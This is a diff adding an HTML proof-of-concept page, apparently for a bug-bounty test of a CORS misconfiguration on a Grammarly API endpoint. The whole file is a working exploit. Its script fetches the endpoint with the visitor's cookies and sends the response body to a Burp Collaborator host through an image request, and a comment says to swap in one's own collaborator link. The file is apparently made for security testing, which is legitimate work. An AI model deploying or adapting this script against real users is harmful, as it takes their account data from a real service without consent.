@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <h2>Grammarly CORS POC</h2>
+    <script>
+      (async () => {
+        try {
+          // target endpoint
+          const target = "https://capi.grammarly.com/api/deactivated-suggestions/settings";
+
+          // try to fetch with victim's cookies
+          const res = await fetch(target, {
+            method: "GET",
+            credentials: "include"
+          });
+
+          const text = await res.text();
+
+          // exfiltrate response body to your collab domain
+          // (replace with your real Burp Collaborator link)
+          const exfil = "https://569eia9huyq9b7kmkykeujkwdnje7ev3.oastify.com/?data=" + 
+                        encodeURIComponent(text);
+
+          // trigger the exfil via image load
+          new Image().src = exfil;
+
+          document.body.innerHTML += "<pre>Attempted exfil... check collaborator.</pre>";
+        } catch (e) {
+          document.body.innerHTML += "<pre>Blocked by CORS: " + e + "</pre>";
+        }
+      })();
+    </script>
+  </body>
+</html>
